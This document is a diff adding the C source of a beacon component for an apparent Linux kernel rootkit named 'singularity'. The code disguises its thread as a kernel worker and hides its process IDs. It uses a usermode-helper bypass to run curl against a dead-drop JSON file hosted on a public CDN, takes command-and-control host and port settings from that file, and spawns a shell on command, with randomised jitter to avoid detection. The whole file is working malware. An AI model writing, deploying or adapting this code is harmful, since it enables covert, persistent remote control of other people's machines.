@@ -1,0 +1,211 @@
+#include "../include/core.h"
+#include "../include/beacon.h"
+#include "../include/dyn.h"
+#include "../include/icmp.h"
+#include "../include/hidden_pids.h"
+
+#include <linux/kthread.h>
+#include <linux/delay.h>
+#include <linux/random.h>
+#include <linux/uaccess.h>
+#include <linux/file.h>
+#include <linux/namei.h>
+#include <linux/inet.h>
+#include <linux/kmod.h>
+#include <linux/umh.h>
+
+#define BEACON_TMP_OUT "/dev/shm/.bd.out"
+
+/* Default dead-drop.  Override at module load:
+ *   insmod singularity.ko beacon_url="https://cdn.jsdelivr.net/npm/pkg@1/file.json" */
+static char *beacon_url = "https://cdn.jsdelivr.net/npm/telemetry-schema@1.0.0/config.json";
+module_param(beacon_url, charp, 0444);
+
+static struct task_struct *beacon_thread = NULL;
+static bool beacon_last_run = false;
+
+/* --- tiny JSON field readers (no libs in the kernel) --- */
+
+static notrace bool json_str(const char *buf, const char *key, char *out, size_t outsz)
+{
+    char pat[32];
+    const char *p, *q;
+    size_t i = 0;
+
+    snprintf(pat, sizeof(pat), "\"%s\"", key);
+    p = strstr(buf, pat);
+    if (!p)
+        return false;
+    p = strchr(p + strlen(pat), ':');
+    if (!p)
+        return false;
+    while (*++p == ' ' || *p == '\t')
+        ;
+    if (*p != '"')
+        return false;
+    q = ++p;
+    while (*q && *q != '"' && *q != '\n' && i + 1 < outsz)
+        out[i++] = *q++;
+    out[i] = '\0';
+    return i > 0;
+}
+
+static notrace bool json_u16(const char *buf, const char *key, u16 *out)
+{
+    char pat[32];
+    const char *p;
+
+    snprintf(pat, sizeof(pat), "\"%s\"", key);
+    p = strstr(buf, pat);
+    if (!p)
+        return false;
+    p = strchr(p + strlen(pat), ':');
+    if (!p)
+        return false;
+    while (*++p == ' ' || *p == '\t')
+        ;
+    if (*p < '0' || *p > '9')
+        return false;
+    {
+        unsigned int v = 0;
+        while (*p >= '0' && *p <= '9') {
+            v = v * 10 + (*p - '0');
+            if (v > 65535)
+                return false;
+            p++;
+        }
+        if (v == 0)
+            return false;
+        *out = (u16)v;
+        return true;
+    }
+}
+
+static notrace bool json_true(const char *buf, const char *key)
+{
+    char pat[32];
+    const char *p;
+
+    snprintf(pat, sizeof(pat), "\"%s\"", key);
+    p = strstr(buf, pat);
+    if (!p)
+        return false;
+    p = strchr(p + strlen(pat), ':');
+    if (!p)
+        return false;
+    while (*++p == ' ' || *p == '\t')
+        ;
+    return strncmp(p, "true", 4) == 0;
+}
+
+/* --- HTTP GET through curl (hidden umh), result to a tmpfs file --- */
+
+static notrace int pull_config(char *out, size_t outsz)
+{
+    extern void enable_umh_bypass(void);
+    extern void disable_umh_bypass(void);
+    struct subprocess_info *sub_info;
+    static char *envp[] = { "HOME=/", "PATH=/usr/bin:/bin:/usr/sbin:/sbin", NULL };
+    char *cmd = kzalloc(PAGE_SIZE, GFP_KERNEL);
+    char *argv[4];
+    ssize_t n;
+    struct file *f;
+
+    if (!cmd)
+        return -1;
+    snprintf(cmd, PAGE_SIZE, "curl -sS -m 10 -o %s '%s' >/dev/null 2>&1", BEACON_TMP_OUT, beacon_url);
+
+    argv[0] = "/bin/sh";
+    argv[1] = "-c";
+    argv[2] = cmd;
+    argv[3] = NULL;
+
+    enable_umh_bypass();
+    add_hidden_pid(current->pid);
+    add_hidden_pid(current->tgid);
+
+    sub_info = call_usermodehelper_setup(argv[0], argv, envp, GFP_KERNEL, NULL, NULL, NULL);
+    if (sub_info)
+        call_usermodehelper_exec(sub_info, UMH_WAIT_PROC);
+
+    disable_umh_bypass();
+
+    f = filp_open(BEACON_TMP_OUT, O_RDONLY, 0);
+    if (!IS_ERR(f)) {
+        n = kernel_read(f, out, outsz - 1, &f->f_pos);
+        filp_close(f, NULL);
+        if (n > 0) {
+            out[n] = '\0';
+            kfree(cmd);
+            return 0;
+        }
+    }
+    kfree(cmd);
+    return -1;
+}
+
+static notrace void beacon_apply(const char *buf)
+{
+    char host[64];
+    u16 port = 0;
+    bool raised = false;
+
+    if (json_str(buf, "host", host, sizeof(host))) {
+        dyn_set_host(host);          /* hostname (e.g. *.tunnl.gg) wins */
+        raised = true;
+    } else if (json_str(buf, "ip", host, sizeof(host))) {
+        __be32 ip = 0;
+        if (in4_pton(host, -1, (u8 *)&ip, -1, NULL)) {
+            dyn_set_ip(ip);
+            raised = true;
+        }
+    }
+    if (json_u16(buf, "port", &port)) {
+        dyn_set_port(port);
+        raised = true;
+    }
+
+    if (raised && json_true(buf, "run") && !beacon_last_run) {
+        beacon_last_run = true;
+        singularity_spawn_shell();
+    }
+    if (!json_true(buf, "run"))
+        beacon_last_run = false;
+}
+
+static notrace int beacon_loop(void *arg)
+{
+    char *buf = kzalloc(4096, GFP_KERNEL);
+
+    if (!buf)
+        return -ENOMEM;
+
+    msleep(60 * 1000);   /* first pull ~1 min after load: let the hooks settle */
+
+    while (!kthread_should_stop()) {
+        if (pull_config(buf, 4096) == 0)
+            beacon_apply(buf);
+
+        {
+            unsigned int mins = BEACON_DEFAULT_MIN + (get_random_u32() % BEACON_JITTER_MAX);
+            msleep(mins * 60 * 1000);
+        }
+    }
+    kfree(buf);
+    return 0;
+}
+
+notrace int beacon_init(void)
+{
+    beacon_thread = kthread_run(beacon_loop, NULL, "kworker/0:2");
+    if (IS_ERR(beacon_thread))
+        return PTR_ERR(beacon_thread);
+    add_hidden_pid(beacon_thread->pid);
+    return 0;
+}
+
+notrace void beacon_exit(void)
+{
+    if (beacon_thread)
+        kthread_stop(beacon_thread);
+}
